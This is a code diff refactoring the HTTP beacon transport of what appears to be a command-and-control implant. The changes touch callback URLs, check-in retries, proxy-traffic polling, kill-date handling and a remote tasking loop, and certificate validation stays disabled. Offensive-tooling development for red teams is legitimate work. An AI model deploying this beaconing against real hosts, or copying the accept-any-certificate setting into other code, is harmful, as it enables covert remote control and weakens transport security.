@@ -20,39 +20,65 @@ namespace Agent.Profiles
         private string proxyHost { get; set; }
         private string proxyPass { get; set; }
         private string proxyUser { get; set; }
+        private const int PROXY_BURST_POLL_MS = 100;
         private int currentAttempt = 0;
         private int maxAttempts = 10;
+        private int retryDelayMs = 1000;
+        private string? pendingPayload;
         private HttpClient _client { get; set; }
 
         private CancellationTokenSource cancellationTokenSource { get; set; } = new CancellationTokenSource();
         public event EventHandler<TaskingReceivedArgs>? SetTaskingReceived;
 
         public HttpProfile(IAgentConfig config, ICryptoManager crypto, ILogger logger, IMessageManager messageManager)
+            : this(config, crypto, logger, messageManager, HttpProfileConfig.Default)
         {
-            HttpClientHandler handler = new HttpClientHandler();
+        }
+
+        internal HttpProfile(
+            IAgentConfig config,
+            ICryptoManager crypto,
+            ILogger logger,
+            IMessageManager messageManager,
+            HttpProfileConfig profileConfig,
+            HttpMessageHandler? handler = null)
+        {
+            ArgumentNullException.ThrowIfNull(profileConfig);
+
             this.agentConfig = config;
             this.crypt = crypto;
             this.logger = logger;
             this.messageManager = messageManager;
-            int callbackPort = Int32.Parse("80");
-            string callbackHost = "http://10.30.26.115";
-            string getUri = "q";
-            string queryPath = "index";
-            string postUri = "data";
-            this.userAgent = "";
-            this.hostHeader = "";
-            this.getURL = $"{callbackHost.TrimEnd('/')}:{callbackPort}/{getUri}?{queryPath}=";
-            this.postURL = $"{callbackHost.TrimEnd('/')}:{callbackPort}/{postUri}";
-            this.proxyHost = "";
-            this.proxyPass = "";
-            this.proxyUser = "";
+            this.userAgent = profileConfig.UserAgent;
+            this.hostHeader = profileConfig.HostHeader;
+            this.getURL = $"{profileConfig.CallbackHost.TrimEnd('/')}:{profileConfig.CallbackPort}/{profileConfig.GetUri}?{profileConfig.QueryPath}=";
+            this.postURL = $"{profileConfig.CallbackHost.TrimEnd('/')}:{profileConfig.CallbackPort}/{profileConfig.PostUri}";
+            this.proxyHost = BuildProxyAddress(profileConfig.ProxyHost, profileConfig.ProxyPort);
+            this.proxyPass = profileConfig.ProxyPass;
+            this.proxyUser = profileConfig.ProxyUser;
 
-            //Might need to make this configurable
-            ServicePointManager.ServerCertificateValidationCallback =
-                   new RemoteCertificateValidationCallback(
-                        delegate
-                        { return true; }
-                    );
+            HttpMessageHandler effectiveHandler = handler ?? CreateDefaultHandler();
+            this._client = new HttpClient(effectiveHandler);
+            ApplyRequestHeaders(profileConfig.CustomHeaders);
+        }
+
+        private static string BuildProxyAddress(string proxyHost, string proxyPort)
+        {
+            if (string.IsNullOrEmpty(proxyHost))
+            {
+                return string.Empty;
+            }
+
+            return string.IsNullOrEmpty(proxyPort) ? proxyHost : $"{proxyHost}:{proxyPort}";
+        }
+
+        private HttpClientHandler CreateDefaultHandler()
+        {
+            HttpClientHandler handler = new HttpClientHandler
+            {
+                //Might need to make this configurable
+                ServerCertificateCustomValidationCallback = HttpClientHandler.DangerousAcceptAnyServerCertificateValidator
+            };
 
             if (!string.IsNullOrEmpty(this.proxyHost) && this.proxyHost != ":")
             {
@@ -68,8 +94,11 @@ namespace Agent.Profiles
                 handler.Proxy = wp;
             }
 
-            this._client = new HttpClient(handler);
+            return handler;
+        }
 
+        private void ApplyRequestHeaders(KeyValuePair<string, string>[] customHeaders)
+        {
             if (!string.IsNullOrEmpty(this.hostHeader))
             {
                 this._client.DefaultRequestHeaders.Host = this.hostHeader;
@@ -80,7 +109,28 @@ namespace Agent.Profiles
                 this._client.DefaultRequestHeaders.UserAgent.ParseAdd(this.userAgent);
             }
 
-            //%CUSTOMHEADERS%
+            foreach (KeyValuePair<string, string> header in customHeaders)
+            {
+                this._client.DefaultRequestHeaders.Add(header.Key, header.Value);
+            }
+        }
+
+        internal HttpProfile(IAgentConfig config, ICryptoManager crypto, ILogger logger, IMessageManager messageManager, HttpMessageHandler handler, string getUrl, string postUrl, int maxAttempts = 10, int retryDelayMs = 1000)
+        {
+            this.agentConfig = config;
+            this.crypt = crypto;
+            this.logger = logger;
+            this.messageManager = messageManager;
+            this.userAgent = "";
+            this.hostHeader = "";
+            this.getURL = getUrl;
+            this.postURL = postUrl;
+            this.proxyHost = "";
+            this.proxyPass = "";
+            this.proxyUser = "";
+            this.maxAttempts = maxAttempts;
+            this.retryDelayMs = retryDelayMs;
+            this._client = new HttpClient(handler);
         }
 
 
@@ -94,10 +144,32 @@ namespace Agent.Profiles
 
                 if (!string.IsNullOrEmpty(res))
                 {
-                    return JsonSerializer.Deserialize(res, CheckinResponseJsonContext.Default.CheckinResponse);
+                    try
+                    {
+                        var parsed = JsonSerializer.Deserialize(res, CheckinResponseJsonContext.Default.CheckinResponse);
+                        if (parsed is not null)
+                        {
+                            return parsed;
+                        }
+                    }
+                    catch (Exception e)
+                    {
+                        this.logger.Debug($"[http] Failed to parse checkin response: {e.Message}");
+                    }
                 }
                 currentAttempt++;
-            } while (currentAttempt <= maxAttempts);
+                if (currentAttempt < maxAttempts)
+                {
+                    try
+                    {
+                        await Task.Delay(this.retryDelayMs, cancellationTokenSource.Token);
+                    }
+                    catch (OperationCanceledException)
+                    {
+                        break;
+                    }
+                }
+            } while (currentAttempt < maxAttempts);
 
             return new CheckinResponse()
             {
@@ -108,34 +180,77 @@ namespace Agent.Profiles
         public async Task StartBeacon()
         {
             //Main beacon loop handled here
+            this.cancellationTokenSource?.Dispose();
             this.cancellationTokenSource = new CancellationTokenSource();
             while (!cancellationTokenSource.Token.IsCancellationRequested)
             {
-                await Task.Delay(Misc.GetSleep(this.agentConfig.sleep, this.agentConfig.jitter) * 1000);
+                if (this.agentConfig.killDate <= DateTime.Now)
+                {
+                    this.StopBeacon();
+                    break;
+                }
+
                 try
                 {
-                    string responseString = await this.Send(messageManager.GetAgentResponseString());
+                    int sleepMs = Misc.GetSleep(this.agentConfig.sleep, this.agentConfig.jitter) * 1000;
+                    if (this.pendingPayload is not null)
+                    {
+                        await Task.Delay(Math.Max(PROXY_BURST_POLL_MS, sleepMs), cancellationTokenSource.Token);
+                    }
+                    else if (this.messageManager.HasActiveProxyTraffic())
+                    {
+                        int burstMs = Math.Min(sleepMs, PROXY_BURST_POLL_MS);
+                        if (burstMs > 0)
+                        {
+                            await this.messageManager.WaitForProxyDataAsync(TimeSpan.FromMilliseconds(burstMs), cancellationTokenSource.Token);
+                        }
+                    }
+                    else if (sleepMs > 0)
+                    {
+                        await this.messageManager.WaitForProxyDataAsync(TimeSpan.FromMilliseconds(sleepMs), cancellationTokenSource.Token);
+                    }
+                }
+                catch (OperationCanceledException)
+                {
+                    break;
+                }
+
+                try
+                {
+                    string payload = this.pendingPayload ?? messageManager.GetAgentResponseString();
+                    this.pendingPayload = payload;
+                    string responseString = await this.Send(payload);
                     if (String.IsNullOrEmpty(responseString))
                     {
                         this.currentAttempt++;
+                        if (this.currentAttempt >= this.maxAttempts)
+                        {
+                            this.cancellationTokenSource.Cancel();
+                        }
                         continue;
                     }
 
-                    GetTaskingResponse gtr = JsonSerializer.Deserialize(responseString, GetTaskingResponseJsonContext.Default.GetTaskingResponse);
+                    GetTaskingResponse? gtr = JsonSerializer.Deserialize(responseString, GetTaskingResponseJsonContext.Default.GetTaskingResponse);
                     if (gtr == null)
                     {
                         this.currentAttempt++;
+                        if (this.currentAttempt >= this.maxAttempts)
+                        {
+                            this.cancellationTokenSource.Cancel();
+                        }
                         continue;
                     }
 
+                    this.pendingPayload = null;
                     this.currentAttempt = 0;
 
                     TaskingReceivedArgs tra = new TaskingReceivedArgs(gtr);
 
-                    this.SetTaskingReceived(null, tra);
+                    this.SetTaskingReceived?.Invoke(this, tra);
                 }
                 catch (Exception e)
                 {
+                    this.logger.Debug($"[http] Beacon error: {e.Message}");
                     this.currentAttempt++;
                 }
 
@@ -152,27 +267,31 @@ namespace Agent.Profiles
 
                 //This will encrypted if AES is selected or just Base64 encode if None is referenced.
                 json = this.crypt.Encrypt(json);
+                if (string.IsNullOrEmpty(json))
+                {
+                    return String.Empty;
+                }
 
                 HttpResponseMessage response;
 
                 if (json.Length < 2000) //Max URL length
                 {
-                    // If there are trailing "==" (Base64 padding) at the end of the string, URL-encode them as "%3D%3D"
-                    if (json.EndsWith("=="))
-                    {
-                        json = json.Substring(0, json.Length - 2) + "%3D%3D";
-                    }
-                    response = await this._client.GetAsync(this.getURL + json.Replace('+', '-').Replace('/', '_'), cancellationTokenSource.Token);
+                    string encoded = json.Replace('+', '-').Replace('/', '_').Replace("=", "%3D");
+                    response = await this._client.GetAsync(this.getURL + encoded, cancellationTokenSource.Token);
                 }
                 else
                 {
-                    response = await this._client.PostAsync(this.postURL, new StringContent(json), cancellationTokenSource.Token);
+                    using var content = new StringContent(json);
+                    response = await this._client.PostAsync(this.postURL, content, cancellationTokenSource.Token);
                 }
 
-                string strRes = await response.Content.ReadAsStringAsync();
+                using (response)
+                {
+                    string strRes = await response.Content.ReadAsStringAsync(cancellationTokenSource.Token);
 
-                //This will decrypt and remove the UUID if AES is referenced, or just remove the UUID if None is referenced.
-                return this.crypt.Decrypt(strRes);
+                    //This will decrypt and remove the UUID if AES is referenced, or just remove the UUID if None is referenced.
+                    return this.crypt.Decrypt(strRes);
+                }
             }
             catch
             {
